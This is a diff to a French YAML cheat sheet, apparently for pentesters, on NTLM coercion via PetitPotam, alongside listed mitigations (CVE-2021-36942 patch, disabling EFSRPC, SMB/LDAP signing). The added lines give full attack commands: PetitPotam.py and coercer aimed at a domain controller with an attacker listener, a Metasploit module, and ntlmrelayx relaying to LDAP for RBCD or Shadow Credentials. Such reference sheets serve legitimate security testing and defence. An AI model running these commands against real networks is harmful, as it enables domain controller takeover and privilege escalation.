@@ -41,5 +41,7 @@ sections:
       - "**Parade** : correctif CVE-2021-36942, désactiver EFSRPC si inutile, signature SMB et LDAP."
   - titre: Outils
     points:
-      - "`python3 PetitPotam.py -d domaine.lab -u utilisateur -p motdepasse hote-attaquant dc01.domaine.lab`"
-      - "`coercer` regroupe toutes les variantes de coercition."
+
+      - "`python3 PetitPotam.py -u utilisateur -p motdepasse -d domaine.lab hote-attaquant.domaine.lab dc01.domaine.lab` (topotam/PetitPotam) — hôte d'écoute puis cible ; `-pipe` choisit le canal (`efsr`, `lsarpc` par défaut, `samr`, `netlogon`, `lsass`, `all`), `-hashes` ou `-k -no-pass` pour l'authentification."
+      - "`coercer coerce -u administrateur -p motdepasse -d domaine.lab --target 10.0.0.10 --listener-ip 10.0.0.50` essaie toutes les méthodes ; `coercer scan` et `coercer fuzz` avant, pour ne garder que celles qui passent. Metasploit : `auxiliary/scanner/dcerpc/petitpotam`."
+      - "Côté réception : `ntlmrelayx.py -t ldap://dc01.domaine.lab --delegate-access --no-dump` (RBCD) ou `-t ldaps://dc02.domaine.lab` (Shadow Credentials), voir les fiches dédiées."
